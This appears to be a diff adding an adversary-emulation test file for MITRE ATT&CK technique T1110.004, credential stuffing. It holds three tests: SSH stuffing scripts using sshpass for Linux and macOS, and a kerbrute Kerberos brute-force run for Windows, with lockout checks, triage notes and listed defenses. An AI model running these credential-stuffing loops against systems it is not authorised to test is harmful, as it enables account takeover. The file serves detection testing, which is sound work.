@@ -1,0 +1,217 @@
+attack_technique: T1110.004
+display_name: 'Brute Force: Credential Stuffing'
+tactics:
+  - credential-access
+description: Adversaries try username and password pairs taken from breaches or vendor default lists against logon
+  services, betting that people and devices reuse them. Unlike spraying or guessing, each account gets the specific
+  password that is known (or likely) to go with it.
+defenses:
+  - Multi-factor authentication on every remote logon service.
+  - Removing or changing vendor default accounts and passwords.
+  - Alerting on many failed logons across many accounts from one source, and blocking known breached passwords.
+tests:
+  - id: f3b125bb-581e-4a57-8914-cc8f531a2340
+    name: Default credentials stuffed into SSH with sshpass (Linux)
+    description: Tries user:password pairs from a list of vendor defaults against an SSH server with sshpass, one
+      pair per connection.
+    source:
+      type: art
+      art_guid: 4f08197a-2a8a-472d-9589-cd2895ef22ad
+      art_name: SSH Credential Stuffing From Linux
+      changes: Tries only the first max_pairs pairs (25 by default, ART tries all 482), one password prompt per connection,
+        never writes the host key to known_hosts (ART's StrictHostKeyChecking=no adds it), passes the password through
+        SSHPASS rather than the command line, runs exit instead of opening an interactive shell when a pair works,
+        and reports any pair that works; the list comes from the hash-pinned manifest; skipped when nothing answers
+        on port 22.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      target_host:
+        description: SSH server to try the pairs against.
+        type: string
+        default: localhost
+      max_pairs:
+        description: How many user:password pairs from the list to try (the list has 482).
+        type: string
+        default: '25'
+    dependencies:
+      - tool: art-t1110-004-credstuff
+      - check: command -v sshpass >/dev/null 2>&1
+        shell: sh
+        description: sshpass is installed
+      - check: if command -v nc >/dev/null 2>&1; then nc -z -w 5 "#{target_host}" 22; else exec 3<>"/dev/tcp/#{target_host}/22";
+          fi
+        shell: bash
+        description: An SSH server answers on port 22 of target_host
+    execute:
+      shell: bash
+      command: |
+        LIST="#{tool:art-t1110-004-credstuff}"
+        tried=0; valid=0
+        for pair in $(head -n "#{max_pairs}" "$LIST"); do
+          u=${pair%%:*}; p=${pair#*:}
+          # One password prompt per connection, no host key written to known_hosts, and exit straight away if a pair works
+          SSHPASS="$p" sshpass -e ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o NumberOfPasswordPrompts=1 \
+            -o PreferredAuthentications=password,keyboard-interactive -o PubkeyAuthentication=no -o ConnectTimeout=5 \
+            "$u@#{target_host}" exit </dev/null >/dev/null 2>&1
+          rc=$?
+          tried=$((tried + 1))
+          if [ "$rc" -eq 0 ]; then valid=$((valid + 1)); echo "VALID default credential for account $u on #{target_host}"; fi
+        done
+        echo "tried $tried pairs against #{target_host}, $valid worked"
+        [ "$tried" -gt 0 ] || exit 1
+      timeout_seconds: 900
+    success_criteria: Every pair was tried; any pair that worked is reported (that is a finding to fix).
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: Many failed SSH password logons from one source across many account names (admin, root, support, guest)
+        in a short time; sshpass in process lists; any success after the failures.
+      false_positives: Vulnerability scanners and audit tools that check for default credentials; agree a scan window
+        with the team that runs them.
+    references:
+      - https://attack.mitre.org/techniques/T1110/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.004/T1110.004.yaml
+
+  - id: f00125a9-f25a-4ac8-aa1e-97b7e5cf63c6
+    name: Default credentials stuffed into SSH with sshpass (macOS)
+    description: Tries user:password pairs from a list of vendor defaults against an SSH server with sshpass from
+      a Mac, one pair per connection.
+    source:
+      type: art
+      art_guid: d546a3d9-0be5-40c7-ad82-5a7d79e1b66b
+      art_name: SSH Credential Stuffing From MacOS
+      changes: Tries only the first max_pairs pairs (25 by default, ART tries all 482), one password prompt per connection,
+        never writes the host key to known_hosts (ART's StrictHostKeyChecking=no adds it), passes the password through
+        SSHPASS rather than the command line, runs exit instead of opening an interactive shell when a pair works,
+        and reports any pair that works; the list comes from the hash-pinned manifest; skipped when nothing answers
+        on port 22. ART installs Homebrew and sshpass; here sshpass must already be installed.
+    platforms:
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      target_host:
+        description: SSH server to try the pairs against.
+        type: string
+        default: localhost
+      max_pairs:
+        description: How many user:password pairs from the list to try (the list has 482).
+        type: string
+        default: '25'
+    dependencies:
+      - tool: art-t1110-004-credstuff
+      - check: command -v sshpass >/dev/null 2>&1
+        shell: sh
+        description: sshpass is installed
+      - check: if command -v nc >/dev/null 2>&1; then nc -z -w 5 "#{target_host}" 22; else exec 3<>"/dev/tcp/#{target_host}/22";
+          fi
+        shell: bash
+        description: An SSH server answers on port 22 of target_host
+    execute:
+      shell: bash
+      command: |
+        LIST="#{tool:art-t1110-004-credstuff}"
+        tried=0; valid=0
+        for pair in $(head -n "#{max_pairs}" "$LIST"); do
+          u=${pair%%:*}; p=${pair#*:}
+          # One password prompt per connection, no host key written to known_hosts, and exit straight away if a pair works
+          SSHPASS="$p" sshpass -e ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o NumberOfPasswordPrompts=1 \
+            -o PreferredAuthentications=password,keyboard-interactive -o PubkeyAuthentication=no -o ConnectTimeout=5 \
+            "$u@#{target_host}" exit </dev/null >/dev/null 2>&1
+          rc=$?
+          tried=$((tried + 1))
+          if [ "$rc" -eq 0 ]; then valid=$((valid + 1)); echo "VALID default credential for account $u on #{target_host}"; fi
+        done
+        echo "tried $tried pairs against #{target_host}, $valid worked"
+        [ "$tried" -gt 0 ] || exit 1
+      timeout_seconds: 900
+    success_criteria: Every pair was tried; any pair that worked is reported (that is a finding to fix).
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: Many failed SSH password logons from one source across many account names (admin, root, support, guest)
+        in a short time; sshpass in process lists; any success after the failures.
+      false_positives: Vulnerability scanners and audit tools that check for default credentials; agree a scan window
+        with the team that runs them.
+    references:
+      - https://attack.mitre.org/techniques/T1110/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.004/T1110.004.yaml
+
+  - id: f5e302e9-e2fb-46ae-aeb6-4d33e72d32c7
+    name: Credential pairs tried over Kerberos with kerbrute bruteforce
+    description: Tries the user:password pairs in ART's bruteforce.txt (Test1 to Test4, one pair per account) against
+      a domain controller with kerbrute's bruteforce mode, which uses Kerberos pre-authentication.
+    source:
+      type: art
+      art_guid: 4852c630-87a9-409b-bb5e-5dc12c9ebcde
+      art_name: Brute Force:Credential Stuffing using Kerbrute Tool
+      changes: kerbrute and the pair list come from the hash-pinned manifest; runs only on domain-joined hosts whose
+        lockout threshold is Never or at least 2, so one attempt per account cannot lock anyone out; success checks
+        kerbrute completed.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      domaincontroller:
+        description: Domain controller.
+        type: string
+        default: $ENV:userdnsdomain
+      domain:
+        description: Domain.
+        type: string
+        default: $ENV:userdomain
+    dependencies:
+      - tool: kerbrute
+      - tool: art-t1110-004-bruteforce
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+      - check: |
+          $t = (net accounts /domain | Select-String "Lockout threshold").ToString()
+          if ($t -match "Never" -or ([int]($t -replace "\D", "")) -ge 2) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The domain's lockout threshold is Never or at least 2, so one attempt per account cannot lock
+          anyone out
+    execute:
+      shell: powershell
+      command: |
+        & "#{tool:kerbrute}" bruteforce --dc #{domaincontroller} -d #{domain} "#{tool:art-t1110-004-bruteforce}"
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        exit 0
+    success_criteria: kerbrute tries every pair and exits 0.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Kerberos pre-authentication failures (4771, failure code 0x18) and unknown-principal errors (4768, 0x6)
+        for several accounts from one workstation in seconds; kerbrute's user agent-less AS-REQs come straight from
+        a user process, not lsass.
+      false_positives: Mistyped passwords from shared kiosks or services with stale credentials; those repeat one
+        account, not a list.
+    references:
+      - https://attack.mitre.org/techniques/T1110/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.004/T1110.004.yaml
